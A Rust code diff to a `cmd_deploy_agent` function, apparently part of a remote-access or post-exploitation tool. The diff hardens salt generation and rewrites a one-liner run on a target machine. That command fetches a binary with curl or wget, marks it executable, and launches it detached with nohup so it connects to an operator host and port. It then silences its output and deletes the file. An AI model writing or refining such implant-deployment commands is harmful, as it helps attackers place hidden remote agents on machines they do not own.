@@ -431,16 +431,11 @@ pub fn cmd_deploy_agent(app: &mut App, args: &str) -> bool {
             .error("native agent deployment is Unix-only for now");
         return false;
     }
-    let salt = crate::util::rand_alpha(8).unwrap_or_default();
+    // 16 hex chars = 8 random bytes (used only when -K is set).
     let salt_hex: String = {
-        // rand_alpha is alphanumeric; derive 16 hex chars from two tokens.
-        let t2 = crate::util::rand_alpha(8).unwrap_or_default();
-        let hex_from = |s: &str| {
-            s.bytes()
-                .map(|b| format!("{:02x}", b % 16))
-                .collect::<String>()
-        };
-        format!("{}{}", hex_from(&salt), hex_from(&t2))
+        let mut bytes = [0u8; 8];
+        let _ = crate::util::fill_random(&mut bytes);
+        bytes.iter().map(|b| format!("{b:02x}")).collect()
     };
     let key_arg = match app.options.key.as_ref() {
         Some(k) => format!(" {}", crate::util::shell_quote(k)),
@@ -457,7 +452,7 @@ pub fn cmd_deploy_agent(app: &mut App, args: &str) -> bool {
     );
     let tls_arg = if app.options.tls { " --tls" } else { "" };
     let cmd = format!(
-        "(curl -s -o {temp} $URL || wget -q -O {temp} $URL) && chmod +x {temp} && (setsid {temp} {host} {port}{tls_arg}{key_arg}{salt_arg} >/dev/null 2>&1 &) && rm -f {temp}",
+        "(curl -s -o {temp} '$URL' || wget -q -O {temp} '$URL') && chmod +x {temp} && (nohup {temp} '{host}' {port}{tls_arg}{key_arg}{salt_arg} >/dev/null 2>&1 &) && (sleep 2; rm -f {temp} &)",
     );
     // Serve the binary; rewrite $URL with the real location.
     let mut served: Option<(String, u32)> = None;
